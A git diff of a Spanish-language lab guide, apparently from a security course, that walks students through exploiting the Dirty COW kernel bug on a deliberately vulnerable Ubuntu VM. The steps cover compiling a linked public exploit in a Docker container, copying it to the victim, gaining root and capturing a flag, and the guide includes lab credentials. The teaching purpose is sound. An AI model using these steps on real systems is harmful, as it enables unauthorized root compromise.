@@ -24,7 +24,7 @@ En la academia se encuentra desplegada una máquina virtual con una versión vul
 Como alumno, ya cuentas con acceso a este sistema mediante un usuario limitado llamado `student`. Tu objetivo será **identificar que el sistema es vulnerable**, **compilar y ejecutar un exploit real**, y **escalar tus privilegios para obtener acceso como root**. Este ejercicio representa una situación realista donde un atacante local, sin privilegios administrativos, logra comprometer completamente el sistema aprovechando una falla en el núcleo del sistema operativo. Los objetivos serán:
 
 - Verificar la versión del kernel de un sistema Linux.
-- Compilar un exploit real con `gcc`.
+- Compilar un exploit real con `g++`, el cual es un compilador que se utiliza para compilar y enlazar programas escritos en **C++**, generando un archivo ejecutable a partir del código fuente.
 - Escalar privilegios de un usuario limitado a `root`.
 - Demostrar el éxito del ataque capturando una flag ubicada en `/root`.
 
@@ -34,6 +34,7 @@ Este tipo de explotación es típica en auditorías de seguridad avanzada y en e
 
 * [Máquina Ubuntu vulnerable con kernel `4.4.0-21-generic` (o similar sin parchear)](https://storage.cloud.google.com/cybersecurity-machines/dirty-cow-lab.ova)
 * Acceso como usuario no privilegiado a la maquina vulnerable (`student:password123`)
+* Maquina kali linux (Atacante)
 
 
 
@@ -54,45 +55,90 @@ Este tipo de explotación es típica en auditorías de seguridad avanzada y en e
     ```bash
     Linux dirtycow-lab 4.4.0-31-generic #50-Ubuntu SMP Tue Sep 6 15:42:33 UTC 2016 x86_64 x86_64 x86_64 
     ```
-2. Anota la version e investiga cómo explotar esa vulnerabilidad utilizando bases de datos como Exploit-DB, GitHub o searchsploit desde Kali. 
-    
-    > AYUDA: Para esta práctica **te proporcionamos un exploit funcional y documentado que puedes [descargar](https://raw.githubusercontent.com/breatheco-de/kernel-exploit-dirtycow-project/refs/heads/main/assets/dirty.c)**.
+2. Anota la version e investiga cómo explotar esa vulnerabilidad utilizando bases de datos como [Exploit-DB](https://www.exploit-db.com/exploits/40847), GitHub o searchsploit desde Kali. Para esta práctica **te proporcionamos un exploit funcional y documentado que puedes [descargar](https://raw.githubusercontent.com/breatheco-de/kernel-exploit-dirtycow-project/refs/heads/main/assets/dirty.cpp)**.
 
 
-### Paso 2: Descargar el exploit
 
-1. Utiliza el siguiente comando para descargar el archivo `dirty.c` desde el repositorio proporcionado por la academia:
+> ⚠️ **¡IMPORTANTE!** La máquina vulnerable no tiene herramientas de compilación instaladas, ni permisos `sudo` para agregarlas. Por eso, debemos compilar el exploit en Kali, dentro de un contenedor Docker con Ubuntu 16.04, que tenga las mismas versiones de glibc, libstdc++ y librerías del sistema de la maquina vulnerada porque de lo contrario dará problemas de versiones.
+
+### Paso 2: Preparar el entorno en Kali con Docker
+
+1. Instala Docker en Kali:
 
     ```bash
-    wget https://raw.githubusercontent.com/breatheco-de/kernel-exploit-dirtycow-project/refs/heads/main/assets/dirty.c
+    sudo apt update
+    sudo apt install docker.io -y
+    sudo systemctl start docker
+    sudo systemctl enable docker
     ```
 
-2. Una vez descargado el archivo, compílalo con gcc:
+2. Descarga la imagen de Ubuntu 16.04:
 
     ```bash
-    gcc dirty.c -o dirty -pthread -lcrypt
+    sudo docker pull ubuntu:16.04
     ```
-    Esto generará un ejecutable llamado dirty listo para ejecutarse.
 
-3. ejecuta el binario:
+3. Lanza un contenedor:
 
     ```bash
+    sudo docker run -it --name compile-ubuntu16 ubuntu:16.04
+    ```
+
+4. Instala herramientas de compilación:
+
+    ```bash
+    apt update
+    apt install build-essential libutil-dev -y
+    ```
+
+### Paso 3: Crear y compilar el exploit dirty.cpp
+
+1. Crea el archivo dentro del contenedor:
+
+    ```bash
+    nano dirty.cpp
+    ```
+
+    (Pega el código completo del exploit [dirty.cpp](https://raw.githubusercontent.com/breatheco-de/kernel-exploit-dirtycow-project/refs/heads/main/assets/dirty.cpp) proporcionado por la academia o desde [Exploit-DB 40847](https://www.exploit-db.com/exploits/40847))
+
+2. Compila el binario:
+
+    ```bash
+    g++ -Wall -pedantic -O2 -std=c++11 -pthread -o dirty dirty.cpp -lutil
+    ```
+
+3. Sal del contenedor:
+
+    ```bash
+    exit
+    ```
+
+4. Copia el binario compilado desde el contenedor a Kali:
+
+    ```bash
+    sudo docker cp compile-ubuntu16:/dirty ./dirty
+    ```
+
+### Paso 4: Ejecutar en la víctima
+
+1. Transfiere el binario a la víctima:
+
+    ```bash
+    scp dirty student@<IP_VICTIMA>:/home/student
+    ```
+
+2. En la víctima, ejecútalo:
+
+    ```bash
+    chmod +x dirty
     ./dirty
     ```
 
-    Este exploit realiza las siguientes acciones:
+    Si el exploit tiene éxito veras un mensaje diciendote la contraseña asignada al usuario root.
 
-    - Crea una copia de seguridad de `/etc/passwd` en `/tmp/passwd.bak`.
-    - Inyecta una nueva línea en `/etc/passwd` con un usuario de nivel root:
+### Paso 5: Escalar privilegios
 
-    ```bash
-    username: firefart  
-    password: firefart
-    ```
-
-
-## Paso 3: Escalar privilegios
-
-1. Una vez finalizada la ejecución del exploit, cambia de usuario.
-2. Verifica que ahora tienes acceso como `root`.
+1. Una vez finalizada la ejecución del exploit, cambia de usuario a `root`.
+2. Verifica que tienes acceso como `root` ingresando la contraseña generada.
 3. Por ultimo captura la flag. Para confirmar el éxito del ataque, lee el contenido del archivo de flag ubicado en el directorio `/root/flag.txt`. Si todo funcionó correctamente, verás el contenido de la flag.
+
